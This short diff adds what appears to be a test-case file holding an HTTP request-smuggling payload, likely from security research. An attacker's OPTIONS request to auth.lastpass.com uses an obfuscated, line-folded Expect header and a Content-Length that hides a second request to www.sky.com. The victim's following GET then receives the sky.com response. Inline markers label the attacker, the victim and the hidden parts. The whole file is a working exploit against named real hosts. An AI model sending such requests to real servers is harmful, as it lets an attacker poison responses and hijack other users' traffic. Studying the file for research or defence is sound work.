@@ -1,0 +1,12 @@
+{[!!!attacker!!!]OPTIONS /anything HTTP/1.1
+Host: auth.lastpass.com
+Expect:
+ 100-continue[!!!hidden - obfuscated!!!]
+Content-Length: 39[!!!visible!!!]
+
+GET / HTTP/1.1
+Host: www.sky.com
+X: y}[!!!recv response 1 here!!!]{[!!!victim!!!]GET /anything HTTP/1.1
+Host: auth.lastpass.com
+
+}[!!!recv response 2 from sky.com here!!!]{
